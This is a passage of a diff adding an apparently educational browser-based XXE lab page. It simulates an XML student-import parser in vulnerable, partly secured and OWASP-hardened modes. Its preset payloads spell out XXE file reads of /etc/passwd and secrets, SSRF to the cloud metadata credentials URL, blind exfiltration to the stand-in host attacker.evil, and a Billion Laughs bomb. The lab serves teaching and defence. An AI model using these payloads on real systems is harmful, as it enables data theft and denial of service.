+                content: "{\n  \"Code\": \"Success\",\n  \"AccessKeyId\": \"ASIAIOSFODNN7EXAMPLE\",\n  \"SecretAccessKey\": \"wJalrXUtnFEMI/K7MDENG/bPxRfiCYEXAMPLEKEY\",\n  \"Token\": \"IQoJb3JpZ2luX2VjE...\"\n}"
+            },
+            "http://127.0.0.1:8080/internal/status": {
+                type: "Internal Network (Localhost)",
+                desc: "Internal admin status page (not reachable from the internet)",
+                content: "INTERNAL ADMIN STATUS: OK\nActive DB Connections: 14\nDebug Mode: ENABLED\nInternal Reset Token: rst_7741_admin"
+            }
+        };
+
+        /* =========================================================
+           2. PRESET XML PAYLOADS
+           ========================================================= */
+        const PRESETS = {
+            normal: `<?xml version="1.0" encoding="UTF-8"?>
+<studentImport>
+  <name>John Doe</name>
+  <comment>Course enrollment: Website Security</comment>
+</studentImport>`,
+
+            file: `<?xml version="1.0" encoding="UTF-8"?>
+<!DOCTYPE studentImport [
+  <!ENTITY xxe SYSTEM "file:///etc/passwd">
+]>
+<studentImport>
+  <name>John Doe</name>
+  <comment>&xxe;</comment>
+</studentImport>`,
+
+            secrets: `<?xml version="1.0" encoding="UTF-8"?>
+<!DOCTYPE studentImport [
+  <!ENTITY config SYSTEM "file:///app/config/db_secrets.ini">
+]>
+<studentImport>
+  <name>John Doe</name>
+  <comment>&config;</comment>
+</studentImport>`,
+
+            ssrf: `<?xml version="1.0" encoding="UTF-8"?>
+<!DOCTYPE studentImport [
+  <!ENTITY cloud SYSTEM "http://169.254.169.254/latest/meta-data/iam/credentials">
+]>
+<studentImport>
+  <name>John Doe</name>
+  <comment>&cloud;</comment>
+</studentImport>`,
+
+            blind: `<?xml version="1.0" encoding="UTF-8"?>
+<!DOCTYPE studentImport [
+  <!ENTITY % file SYSTEM "file:///app/config/api_key.txt">
+  <!ENTITY % exfil SYSTEM "http://attacker.evil/log?data=%file;">
+  %exfil;
+]>
+<studentImport>
+  <name>John Doe</name>
+  <comment>Regular enrollment (no output visible)</comment>
+</studentImport>`,
+
+            bomb: `<?xml version="1.0" encoding="UTF-8"?>
+<!DOCTYPE lolz [
+  <!ENTITY lol1 "lol">
+  <!ENTITY lol2 "&lol1;&lol1;&lol1;&lol1;&lol1;&lol1;&lol1;&lol1;&lol1;&lol1;">
+  <!ENTITY lol3 "&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;">
+  <!ENTITY lol4 "&lol3;&lol3;&lol3;&lol3;&lol3;&lol3;&lol3;&lol3;&lol3;&lol3;">
+  <!ENTITY lol5 "&lol4;&lol4;&lol4;&lol4;&lol4;&lol4;&lol4;&lol4;&lol4;&lol4;">
+  <!ENTITY lol6 "&lol5;&lol5;&lol5;&lol5;&lol5;&lol5;&lol5;&lol5;&lol5;&lol5;">
+  <!ENTITY lol7 "&lol6;&lol6;&lol6;&lol6;&lol6;&lol6;&lol6;&lol6;&lol6;&lol6;">
+  <!ENTITY lol8 "&lol7;&lol7;&lol7;&lol7;&lol7;&lol7;&lol7;&lol7;&lol7;&lol7;">
+  <!ENTITY lol9 "&lol8;&lol8;&lol8;&lol8;&lol8;&lol8;&lol8;&lol8;&lol8;&lol8;">
+]>
+<studentImport>
+  <name>John Doe</name>
+  <comment>&lol9;</comment>
+</studentImport>`
+        };
+
+        /* =========================================================
+           3. APPLICATION STATE
+           ========================================================= */
+        const state = {
+            mode: 'vulnerable', // 'vulnerable' | 'no_external' | 'owasp'
+            activePreset: 'normal',
+            leakedResources: new Set(),
+            oobLogs: [],
+            memoryTimer: null
+        };
+
+        /* =========================================================
+           4. INITIALIZATION & UI HELPERS
+           ========================================================= */
+        function init() {
+            loadPreset('normal');
+            setMode('vulnerable');
+            renderVfs();
+        }
+
+        function setMode(mode) {
+            state.mode = mode;
+
+            // Update mode buttons
+            ['vulnerable', 'no_external', 'owasp'].forEach(m => {
+                const btn = document.getElementById('btn-mode-' + m);
+                btn.classList.toggle('active', m === mode);
+            });
+
+            const descEl = document.getElementById('mode-description');
+            const pillEl = document.getElementById('mode-pill');
+
+            if (mode === 'vulnerable') {
+                descEl.innerHTML = '<strong>Mode 1 (Vulnerable):</strong> The XML parser accepts DTD declarations and automatically resolves external entities (<code>file://</code>, <code>http://</code>).';
+                pillEl.className = 'mode-pill pill-danger';
+                pillEl.textContent = 'DTD=ON | ExternalEntities=ON';
+            } else if (mode === 'no_external') {
+                descEl.innerHTML = '<strong>Mode 2 (Partially Secured):</strong> External entities (<code>file://</code>, <code>http://</code>) are blocked, but <code>&lt;!DOCTYPE&gt;</code> and internal entities remain enabled (still vulnerable to XML Bombs!).';
+                pillEl.className = 'mode-pill pill-warning';
+                pillEl.textContent = 'DTD=ON | ExternalEntities=OFF';
+            } else {
+                descEl.innerHTML = '<strong>Mode 3 (OWASP Best Practice):</strong> <code>disallow-doctype-decl = true</code>. Any XML containing a <code>&lt;!DOCTYPE&gt;</code> is rejected immediately.';
+                pillEl.className = 'mode-pill pill-success';
+                pillEl.textContent = 'disallow-doctype-decl=TRUE';
+            }
+        }
+
+        function loadPreset(key) {
+            state.activePreset = key;
+            document.getElementById('xml-input').value = PRESETS[key];
+            Object.keys(PRESETS).forEach(k => {
+                const btn = document.getElementById('preset-' + k);
+                if (btn) btn.classList.toggle('active', k === key);
+            });
+        }
+
+        function switchTab(tabId) {
+            ['inspector', 'vfs', 'oob', 'code'].forEach(t => {
+                document.getElementById('tab-' + t).classList.toggle('active', t === tabId);
+                document.getElementById('tab-btn-' + t).classList.toggle('active', t === tabId);
+            });
+        }
+
+        function resetLab() {
+            if (state.memoryTimer) clearInterval(state.memoryTimer);
+            state.leakedResources.clear();
+            state.oobLogs = [];
+            setMode('vulnerable');
+            loadPreset('normal');
+            renderVfs();
+            renderOobLogs();
+            document.getElementById('memory-box').style.display = 'none';
+            setResponseBadge('status-idle', 'Waiting for request...');
+            document.getElementById('response-content').innerHTML =
+                '<span style="color:var(--text-muted);">Lab has been reset. Choose a scenario and click <strong>Send XML to Server</strong>.</span>';
+            renderSteps([{
+                type: 'safe',
+                title: 'Lab reset',
+                desc: 'All leaked files, OOB logs, and statuses have been cleared.'
+            }]);
+            showToast('XXE Security Lab has been reset.');
+        }
+
+        function showToast(msg) {
+            const el = document.getElementById('toast');
+            el.textContent = msg;
+            el.classList.add('show');
+            setTimeout(() => el.classList.remove('show'), 2600);
+        }
+
+        function copyToClipboard(text) {
+            const tmp = document.createElement('textarea');
+            tmp.value = text;
+            tmp.style.position = 'fixed';
+            tmp.style.opacity = '0';
+            document.body.appendChild(tmp);
+            tmp.select();
+            try {
+                document.execCommand('copy');
+                showToast('Copied: ' + text);
+            } catch (e) {
+                showToast('Copy failed.');
+            }
+            document.body.removeChild(tmp);
+        }
+
+        function escapeHtml(str) {
+            return String(str)
+                .replace(/&/g, '&amp;')
+                .replace(/</g, '&lt;')
+                .replace(/>/g, '&gt;')
+                .replace(/"/g, '&quot;');
+        }
+
+        /* =========================================================
+           5. DYNAMIC XML / DTD / XXE PARSER SIMULATOR
+           ========================================================= */
+        function sendXmlRequest() {
+            if (state.memoryTimer) clearInterval(state.memoryTimer);
+            document.getElementById('memory-box').style.display = 'none';
+
+            const rawXml = document.getElementById('xml-input').value.trim();
+            const steps = [];
+
+            // Step 1: HTTP POST received
+            steps.push({
+                type: 'safe',
+                title: 'HTTP POST /api/import received',
+                desc: `Server received ${rawXml.length} bytes with Content-Type: application/xml.`,
+                code: `Active policy: ${state.mode === 'vulnerable' ? 'Vulnerable Parser' : state.mode === 'no_external' ? 'External Entities Off' : 'DTD Fully Blocked (OWASP)'}`
+            });
+
+            if (!rawXml) {
+                setResponseBadge('status-403', '400 Bad Request');
+                document.getElementById('response-content').innerHTML = '<div style="color:#fca5a5;">Empty XML payload received.</div>';
+                renderSteps(steps);
+                return;
+            }
+
+            // Step 2: Detect <!DOCTYPE ...>
+            const doctypeRegex = /<!DOCTYPE\s+([^\s\[>]+)(?:\s*\[([\s\S]*?)\])?\s*>/i;
+            const doctypeMatch = rawXml.match(doctypeRegex);
+
+            if (doctypeMatch) {
+                if (state.mode === 'owasp') {
+                    steps.push({
+                        type: 'blocked',
+                        title: '<!DOCTYPE> detected — BLOCKED by OWASP policy',
+                        desc: 'Because disallow-doctype-decl=true is active, the parser immediately rejects the document before any entities are processed.',
+                        code: `DOCTYPE root: ${doctypeMatch[1]} → SecurityException: DTD is forbidden`
+                    });
+                    setResponseBadge('status-403', '403 Forbidden (DTD Blocked)');
+                    document.getElementById('response-content').innerHTML = `
+                        <div class="app-card" style="border-color:var(--info-border);">
+                            <div style="color:#93c5fd;font-weight:700;margin-bottom:4px;">🛡️ Request blocked by XML parser</div>
+                            <div style="font-size:0.82rem;color:var(--text-muted);">
+                                Error message: <code>DTDForbidden: DOCTYPE declaration is not allowed (disallow-doctype-decl = true)</code>.<br>
+                                Both XXE attacks and XML Bombs are completely prevented by this setting.
+                            </div>
+                        </div>`;
+                    renderSteps(steps);
+                    return;
+                } else {
+                    steps.push({
+                        type: 'vuln',
+                        title: '<!DOCTYPE> detected and accepted',
+                        desc: `The parser allows DTD declarations for root element <${doctypeMatch[1]}>.`,
+                        code: `<!DOCTYPE ${doctypeMatch[1]} [ ... ]>`
+                    });
+                }
+            } else {
+                steps.push({
+                    type: 'safe',
+                    title: 'No <!DOCTYPE> present',
+                    desc: 'The XML document contains no DTD or entity declarations.'
+                });
+            }
+
+            // Step 3: Parse <!ENTITY ...> declarations inside the DTD
+            const internalEntities = {};
+            const externalEntities = {};
+            const paramEntities = {};
+            let oobTriggered = false;
+            let leakedAny = false;
+
+            if (doctypeMatch && doctypeMatch[2]) {
+                const dtdBody = doctypeMatch[2];
+                // Match: <!ENTITY (%) name SYSTEM "uri"> or <!ENTITY name "value">
+                const entityRegex = /<!ENTITY\s+(%\s+)?([a-zA-Z0-9_.-]+)\s+(?:(SYSTEM|PUBLIC)\s+["']([^"']+)["']|["']([^"']*)["'])\s*>/gi;
+                let match;
+                let entityCount = 0;
+
+                while ((match = entityRegex.exec(dtdBody)) !== null) {
+                    entityCount++;
+                    const isParam = Boolean(match[1]);
+                    const name = match[2];
+                    const isExternal = Boolean(match[3]);
+                    const uri = match[4];
+                    const literalVal = match[5];
+
+                    if (isExternal) {
+                        if (isParam) {
+                            paramEntities[name] = { external: true, uri };
+                        } else {
+                            externalEntities[name] = uri;
+                        }
+                    } else {
+                        if (isParam) {
+                            paramEntities[name] = { external: false, value: literalVal };
+                        } else {
+                            internalEntities[name] = literalVal;
+                        }
+                    }
+                }
+
+                if (entityCount > 0) {
+                    steps.push({
+                        type: 'vuln',
+                        title: `${entityCount} <!ENTITY> declaration(s) parsed`,
+                        desc: 'The parser registered entities in its internal symbol table.',
+                        code: [
+                            ...Object.keys(externalEntities).map(k => `&${k}; → SYSTEM "${externalEntities[k]}"`),
+                            ...Object.keys(paramEntities).map(k => `%${k}; → ${paramEntities[k].uri || paramEntities[k].value}`),
+                            ...Object.keys(internalEntities).map(k => `&${k}; → "${internalEntities[k].slice(0, 35)}${internalEntities[k].length > 35 ? '...' : ''}"`)
+                        ].join(' | ')
+                    });
+                }
+
+                // Step 4a: Process Parameter Entities (for Blind XXE / OOB)
+                const paramNames = Object.keys(paramEntities);
+                if (paramNames.length > 0) {
+                    if (state.mode === 'no_external') {
+                        steps.push({
+                            type: 'blocked',
+                            title: 'External Parameter Entities blocked',
+                            desc: 'Mode 2 blocks external URI resolution (file:// and http://). The Blind XXE cannot read any file or exfiltrate data to attacker.evil.',
+                            code: 'ExternalEntityBlocked: external network and file requests are disabled'
+                        });
+                        setResponseBadge('status-403', '403 Forbidden (External Entity Blocked)');
+                        document.getElementById('response-content').innerHTML = `
+                            <div class="app-card" style="border-color:var(--info-border);">
+                                <div style="color:#93c5fd;font-weight:700;margin-bottom:4px;">🛡️ External entity blocked</div>
+                                <div style="font-size:0.82rem;color:var(--text-muted);">
+                                    The parser has disabled external URIs. The Blind XXE attack has been stopped.
+                                </div>
+                            </div>`;
+                        renderSteps(steps);
+                        return;
+                    } else {
+                        // Vulnerable mode: resolve parameter entities
+                        const resolvedParams = {};
+                        for (const pName of paramNames) {
+                            const p = paramEntities[pName];
+                            if (p.external) {
+                                let targetUri = p.uri;
+                                // Substitute any %other; inside the URI (e.g., ?data=%file;)
+                                targetUri = targetUri.replace(/%([a-zA-Z0-9_.-]+);/g, (_, ref) => {
+                                    return resolvedParams[ref] ? encodeURIComponent(resolvedParams[ref]) : '';
+                                });
+
+                                if (targetUri.startsWith('http://attacker.evil') || targetUri.startsWith('https://attacker.evil')) {
+                                    oobTriggered = true;
+                                    logOobRequest(targetUri);
+                                    steps.push({
+                                        type: 'vuln',
+                                        title: 'BLIND XXE: Outbound HTTP request to attacker.evil!',
+                                        desc: 'The server itself executed an HTTP GET request to the attacker server with the exfiltrated data in the URL.',
+                                        code: `GET ${targetUri}`
+                                    });
+                                } else if (VIRTUAL_RESOURCES[targetUri]) {
+                                    resolvedParams[pName] = VIRTUAL_RESOURCES[targetUri].content;
+                                    markResourceLeaked(targetUri);
+                                    leakedAny = true;
+                                    steps.push({
+                                        type: 'vuln',
+                                        title: `External resource read via %${pName};`,
+                                        desc: `Parser read a local/internal target without user authorization.`,
+                                        code: targetUri
+                                    });
+                                }
+                            } else {
+                                resolvedParams[pName] = p.value;
+                            }
+                        }
+                    }
+                }
+            }
+
+            // Step 4b: Resolve external general entities (<!ENTITY xxe SYSTEM "...">)
+            const resolvedValues = { ...internalEntities };
+            const extNames = Object.keys(externalEntities);
+
+            if (extNames.length > 0) {
+                if (state.mode === 'no_external') {
+                    steps.push({
+                        type: 'blocked',
+                        title: 'External entity/entities blocked by policy',
+                        desc: `Mode 2 refuses to fetch external resources (${extNames.map(n => externalEntities[n]).join(', ')}).`,
+                        code: 'ExternalEntityBlocked: file:// and http:// are not allowed'
+                    });
+                    setResponseBadge('status-403', '403 Forbidden (External Entity Blocked)');
+                    document.getElementById('response-content').innerHTML = `
+                        <div class="app-card" style="border-color:var(--info-border);">
+                            <div style="color:#93c5fd;font-weight:700;margin-bottom:4px;">🛡️ External entity blocked</div>
+                            <div style="font-size:0.82rem;color:var(--text-muted);">
+                                The XML parser blocks external resources (<code>file://</code> and <code>http://</code>).<br>
+                                <em>Lab tip: now try the <strong>XML Bomb (Billion Laughs)</strong> in this mode to see that internal entities are still dangerous!</em>
+                            </div>
+                        </div>`;
+                    renderSteps(steps);
+                    return;
+                } else {
+                    for (const name of extNames) {
+                        const uri = externalEntities[name];
+                        if (VIRTUAL_RESOURCES[uri]) {
+                            resolvedValues[name] = VIRTUAL_RESOURCES[uri].content;
+                            markResourceLeaked(uri);
+                            leakedAny = true;
+                            steps.push({
+                                type: 'vuln',
+                                title: `External resource resolved for &${name};`,
+                                desc: `The vulnerable parser fetched the contents of ${uri} (${VIRTUAL_RESOURCES[uri].type}).`,
+                                code: uri
+                            });
+                        } else {
+                            resolvedValues[name] = `[File/URL not found on virtual server: ${uri}]`;
+                            steps.push({
+                                type: 'vuln',
+                                title: `Parser attempted to open external resource for &${name};`,
+                                desc: `Target ${uri} does not exist in the virtual filesystem (see Tab 2 for available paths).`,
+                                code: uri
+                            });
+                        }
+                    }
+                }
+            }
+
+            // Step 5: Strip XML prolog and DOCTYPE and expand &entity; references (with XML Bomb detection!)
+            const xmlBody = rawXml
+                .replace(/<\?xml[\s\S]*?\?>/gi, '')
+                .replace(doctypeRegex, '')
+                .trim();
+
+            const expansionResult = expandEntitiesSafely(xmlBody, resolvedValues);
+
+            if (expansionResult.oom) {
+                steps.push({
+                    type: 'vuln',
+                    title: 'XML Bomb (Billion Laughs) detected — Memory exhausted!',
+                    desc: `Nested internal entities grew exponentially (${expansionResult.expansions}+ expansions). Mode "${state.mode === 'no_external' ? 'External Entities Off' : 'Vulnerable Parser'}" does NOT stop this!`,
+                    code: 'HTTP 503 Service Unavailable — Parser Memory Exhausted (DoS)'
+                });
+                renderSteps(steps);
+                simulateMemoryExhaustion();
+                return;
+            }
+
+            if (expansionResult.replacedCount > 0) {
+                steps.push({
+                    type: leakedAny ? 'vuln' : 'safe',
+                    title: `Entity substitution performed (${expansionResult.replacedCount}x)`,
+                    desc: leakedAny
+                        ? 'The contents of the stolen file / internal URL were injected directly into the XML tree.'
+                        : 'Internal entities were substituted into the XML tree.'
+                });
+            }
+
+            // Step 6: Parse the final XML tags (name, comment, etc.)
+            const fields = extractXmlFields(expansionResult.output);
+
+            steps.push({
+                type: leakedAny || oobTriggered ? 'vuln' : 'safe',
+                title: 'HTTP 200 OK returned to client',
+                desc: oobTriggered
+                    ? 'The application returned a normal 200 OK (Blind XXE), but the secret key has meanwhile arrived on Tab 3 (attacker.evil)!'
+                    : leakedAny
+                    ? 'CampusImport processed the XML and reflected the leaked data right back in the application response!'
+                    : 'Student import processed successfully and safely.'
+            });
+
+            renderSteps(steps);
+            renderAppResponse(fields, leakedAny, oobTriggered);
+        }
+
+        // Safe recursive entity expansion with a memory limit to prevent crashing the real browser
+        function expandEntitiesSafely(text, entities) {
+            let current = text;
+            let totalReplacements = 0;
+            let passes = 0;
+            const MAX_PASSES = 15;
+            const MAX_LENGTH = 45000;
+
+            const entityRefRegex = /&([a-zA-Z0-9_.-]+);/g;
+
+            while (passes < MAX_PASSES) {
+                let passReplaced = 0;
+                current = current.replace(entityRefRegex, (full, name) => {
+                    if (Object.prototype.hasOwnProperty.call(entities, name)) {
+                        passReplaced++;
+                        totalReplacements++;
+                        return entities[name];
+                    }
+                    return full;
+                });
+
+                if (current.length > MAX_LENGTH || totalReplacements > 250) {
+                    return { oom: true, expansions: totalReplacements, output: '' };
+                }
+                if (passReplaced === 0) break;
+                passes++;
+            }
+
+            return { oom: false, replacedCount: totalReplacements, output: current };
+        }
+
+        // Extract child elements from <studentImport> (or arbitrary tags)
+        function extractXmlFields(xmlStr) {
+            const fields = [];
+            const tagRegex = /<([a-zA-Z0-9_:-]+)>([\s\S]*?)<\/\1>/g;
+            // Strip optional outer root tag <studentImport>...</studentImport>
+            const innerMatch = xmlStr.match(/<studentImport[^>]*>([\s\S]*?)<\/studentImport>/i);
+            const target = innerMatch ? innerMatch[1] : xmlStr;
+
+            let m;
+            while ((m = tagRegex.exec(target)) !== null) {
+                fields.push({ name: m[1], value: m[2].trim() });
+            }
+            if (fields.length === 0) {
+                fields.push({ name: 'raw_output', value: xmlStr });
+            }
+            return fields;
+        }
+
+        /* =========================================================
+           6. RESPONSE, MEMORY ANIMATION, VFS & OOB RENDERING
+           ========================================================= */
+        function setResponseBadge(cls, text) {
+            const badge = document.getElementById('http-status-badge');
+            badge.className = 'http-status ' + cls;
+            badge.textContent = text;
+        }
+
+        function renderAppResponse(fields, leakedAny, oobTriggered) {
+            if (leakedAny && !oobTriggered) {
+                setResponseBadge('status-200-leak', '200 OK — ⚠️ DATA LEAKED');
+            } else if (oobTriggered) {
+                setResponseBadge('status-200-leak', '200 OK — ⚠️ BLIND XXE (See Tab 3)');
+            } else {
+                setResponseBadge('status-200', '200 OK — Import succeeded');
+            }
+
+            let oobNotice = '';
+            if (oobTriggered) {
+                oobNotice = `
+                    <div style="margin-bottom:10px;padding:10px 12px;border-radius:8px;background:var(--danger-bg);border:1px solid var(--danger-border);color:#fecaca;font-size:0.8rem;">
+                        <strong>Blind XXE executed:</strong> The response below looks completely harmless, but click on <strong>Tab 3: OOB Server (attacker.evil)</strong> to see the stolen API key!
+                    </div>`;
+            }
+
+            const fieldsHtml = fields.map(f => {
+                const isLeakedField = leakedAny && !oobTriggered && f.value.length > 35;
+                return `
+                    <div class="app-field">
+                        <div class="app-field-label">&lt;${escapeHtml(f.name)}&gt;</div>
+                        <div class="app-field-val ${isLeakedField ? 'leaked' : ''}">${escapeHtml(f.value)}</div>
+                    </div>`;
+            }).join('');
+
+            document.getElementById('response-content').innerHTML = `
+                ${oobNotice}
+                <div class="app-card">
+                    <div style="font-size:0.8rem;font-weight:700;color:#fff;margin-bottom:10px;">
+                        CampusImport — Processed student data:
+                    </div>
+                    ${fieldsHtml}
+                </div>`;
+        }
+
+        function simulateMemoryExhaustion() {
+            const memBox = document.getElementById('memory-box');
+            const fill = document.getElementById('memory-bar-fill');
+            const pct = document.getElementById('memory-pct');
+
+            memBox.style.display = 'block';
+            fill.style.width = '5%';
+            pct.textContent = '5%';
+            setResponseBadge('status-idle', 'Parser expanding entities...');
+            document.getElementById('response-content').innerHTML =
+                '<span style="color:#fcd34d;">Expanding nested entities (&amp;lol9; → 10^9 copies)...</span>';
+
+            let progress = 5;
+            state.memoryTimer = setInterval(() => {
+                progress += Math.floor(Math.random() * 18) + 12;
+                if (progress >= 100) {
+                    progress = 100;
+                    clearInterval(state.memoryTimer);
+                    fill.style.width = '100%';
+                    pct.textContent = '100% (OOM!)';
+                    setResponseBadge('status-503', '503 Service Unavailable (Memory Exhausted)');
+                    document.getElementById('response-content').innerHTML = `
+                        <div class="app-card" style="border-color:var(--danger-border);">
+                            <div style="color:#fca5a5;font-weight:700;margin-bottom:4px;">💥 Server Crash (Denial of Service)</div>
+                            <div style="font-size:0.82rem;color:var(--text-muted);">
+                                The XML Bomb (Billion Laughs) completely exhausted the parser memory within milliseconds.<br>
+                                <strong>Key takeaway:</strong> Only <em>Mode 3 (DTD Fully Blocked)</em> prevents this attack.
+                            </div>
+                        </div>`;
+                } else {
+                    fill.style.width = progress + '%';
+                    pct.textContent = progress + '%';
+                }
+            }, 90);
+        }
+
+        function renderSteps(steps) {
+            const container = document.getElementById('inspector-steps');
+            container.innerHTML = steps.map((s, idx) => `
+                <div class="step-item ${s.type}">
+                    <div class="step-num">${idx + 1}</div>
+                    <div style="min-width:0;flex:1;">
+                        <div class="step-title">${escapeHtml(s.title)}</div>
+                        <div class="step-desc">${escapeHtml(s.desc)}</div>
+                        ${s.code ? `<div class="step-code">${escapeHtml(s.code)}</div>` : ''}
+                    </div>
+                </div>
+            `).join('');
+        }
+
+        function markResourceLeaked(uri) {
+            state.leakedResources.add(uri);
+            renderVfs();
+        }
+
+        function renderVfs() {
+            const container = document.getElementById('vfs-container');
+            const badge = document.getElementById('badge-vfs');
+            const leakCount = state.leakedResources.size;
+
+            badge.textContent = leakCount;
+            badge.classList.toggle('visible', leakCount > 0);
+
+            container.innerHTML = Object.entries(VIRTUAL_RESOURCES).map(([uri, info], i) => {
+                const isLeaked = state.leakedResources.has(uri);
+                return `
+                    <div class="vfs-item ${isLeaked ? 'leaked' : ''}">
+                        <div class="vfs-top">
+                            <span class="vfs-uri">${escapeHtml(uri)}</span>
+                            <div class="vfs-actions">
+                                ${isLeaked ? '<span class="leak-badge">LEAKED!</span>' : ''}
+                                <button class="btn-mini" onclick="toggleVfsPreview(${i})">Contents</button>
+                                <button class="btn-mini" onclick="copyToClipboard('${uri}')">Copy URI</button>
+                            </div>
+                        </div>
+                        <div class="vfs-desc">${escapeHtml(info.type)} — ${escapeHtml(info.desc)}</div>
+                        <div id="vfs-prev-${i}" class="vfs-preview">${escapeHtml(info.content)}</div>
+                    </div>`;
+            }).join('');
+        }
+
+        function toggleVfsPreview(index) {
+            const el = document.getElementById('vfs-prev-' + index);
+            if (el) el.classList.toggle('open');
+        }
+
+        function logOobRequest(url) {
+            const time = new Date().toLocaleTimeString('en-GB', { hour: '2-digit', minute: '2-digit', second: '2-digit' });
+            let decodedData = '';
+            const qIndex = url.indexOf('data=');
+            if (qIndex !== -1) {
+                try {
+                    decodedData = decodeURIComponent(url.slice(qIndex + 5));
+                } catch (e) {
+                    decodedData = url.slice(qIndex + 5);
+                }
+            }
+            state.oobLogs.unshift({ time, url, decodedData });
+            renderOobLogs();
+        }
+
+        function renderOobLogs() {
+            const term = document.getElementById('oob-terminal');
+            const badge = document.getElementById('badge-oob');
+
+            badge.textContent = state.oobLogs.length;
+            badge.classList.toggle('visible', state.oobLogs.length > 0);
+
+            if (state.oobLogs.length === 0) {
+                term.innerHTML = '<div style="color:var(--text-dim);">[attacker.evil:80] Listening for incoming OOB requests...</div>';
+                return;
+            }
+
+            term.innerHTML = state.oobLogs.map(log => `
+                <div class="oob-entry">
+                    <div class="oob-meta">[${log.time}] INCOMING GET from campus-import.local</div>
+                    <div style="color:#cbd5e1;margin-bottom:5px;word-break:break-all;">${escapeHtml(log.url)}</div>
+                    ${log.decodedData ? `<div class="oob-data">🔓 Decoded exfiltrated data: ${escapeHtml(log.decodedData)}</div>` : ''}
+                </div>
+            `).join('');
+        }
+
+        function clearOobLogs() {
+            state.oobLogs = [];
+            renderOobLogs();
+        }
+
+        // Start the application once the page has loaded
+        window.onload = init;
+    </script>
+</body>
+</html>
